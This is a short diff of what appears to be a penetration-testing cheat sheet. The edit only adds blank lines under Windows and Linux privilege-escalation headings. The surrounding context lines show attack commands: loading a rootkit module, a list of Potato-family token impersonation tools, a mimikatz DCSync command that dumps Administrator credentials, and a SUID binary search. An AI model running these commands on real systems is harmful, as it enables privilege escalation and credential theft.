@@ -151,6 +151,7 @@ insmod rootkit.ko
 ## Privilege Escalation
 
 ### Windows
+
 ```powershell
 # Token impersonation (SeImpersonatePrivilege)
 # Potato family: JuicyPotato, PrintSpoofer, GodPotato, SweetPotato
@@ -174,6 +175,7 @@ mimikatz "lsadump::dcsync /user:Administrator"
 ```
 
 ### Linux
+
 ```bash
 # SUID binaries
 find / -perm -4000 -type f 2>/dev/null
